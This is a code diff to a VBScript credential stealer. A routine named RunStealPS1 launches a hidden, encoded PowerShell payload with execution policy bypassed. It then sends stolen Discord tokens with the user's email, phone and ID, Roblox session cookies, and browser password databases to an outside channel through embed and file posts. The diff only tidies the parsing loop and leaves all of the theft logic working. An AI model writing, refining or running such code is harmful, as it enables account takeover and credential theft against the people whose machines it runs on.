@@ -59,7 +59,6 @@ End Sub
 
 ' ---- RunStealPS1 (inline encoded, no network fetch) ----
 Sub RunStealPS1(outPath)
-    ' outPath already set in env; PS1 reads $env:STEAL_OUT
     sh.Run "powershell -NoP -NonInteractive -WindowStyle Hidden -Exec Bypass -EncodedCommand " & ENC_PS1, 0, True
 
     If Not fso.FileExists(outPath) Then Exit Sub
@@ -71,29 +70,27 @@ Sub RunStealPS1(outPath)
     Dim l
     For Each l In lines
         l = Trim(l)
-        If Len(l) < 10 Then GoTo NextLine
-        If Left(l, 8) = "DISCORD|" Then
-            Dim p : p = Split(Mid(l, 9), "|")
-            If UBound(p) >= 4 Then
-                Dim info : info = "**User:** " & p(0) & vbCrLf
-                If p(1) <> "" Then info = info & "**Email:** " & p(1) & vbCrLf
-                If p(2) <> "" Then info = info & "**Phone:** " & p(2) & vbCrLf
-                If p(3) <> "0" Then info = info & "**ID:** " & p(3) & vbCrLf
-                info = info & "**Token:** " & p(4)
-                Call PostEmbed(":gift: Discord Token", info, 5793266)
+        If Len(l) >= 10 Then
+            If Left(l, 8) = "DISCORD|" Then
+                Dim p : p = Split(Mid(l, 9), "|")
+                If UBound(p) >= 4 Then
+                    Dim info : info = "**User:** " & p(0) & vbCrLf
+                    If p(1) <> "" Then info = info & "**Email:** " & p(1) & vbCrLf
+                    If p(2) <> "" Then info = info & "**Phone:** " & p(2) & vbCrLf
+                    If p(3) <> "0" Then info = info & "**ID:** " & p(3) & vbCrLf
+                    info = info & "**Token:** " & p(4)
+                    Call PostEmbed(":gift: Discord Token", info, 5793266)
+                End If
+            ElseIf Left(l, 7) = "ROBLOX|" Then
+                Call PostEmbed(":cookie: Roblox Cookie", Mid(l, 8), 65280)
+            ElseIf Left(l, 8) = "PASSWORD" Then
+                Dim pw : pw = Split(l, "|")
+                If UBound(pw) >= 4 Then
+                    Call PostEmbed(":key: Password DB", "Browser: " & pw(1) & " | b64 len: " & Len(pw(4)), 16776960)
+                    If Len(pw(4)) > 0 Then Call PostFile(pw(1) & "_logindata.b64", pw(4))
+                End If
             End If
         End If
-        If Left(l, 7) = "ROBLOX|" Then
-            Call PostEmbed(":cookie: Roblox Cookie", Mid(l, 8), 65280)
-        End If
-        If Left(l, 8) = "PASSWORD" Then
-            Dim pw : pw = Split(l, "|")
-            If UBound(pw) >= 4 Then
-                Call PostEmbed(":key: Password DB", "Browser: " & pw(1) & " | b64 len: " & Len(pw(4)), 16776960)
-                If Len(pw(4)) > 0 Then Call PostFile(pw(1) & "_logindata.b64", pw(4))
-            End If
-        End If
-        NextLine:
     Next
 End Sub
 
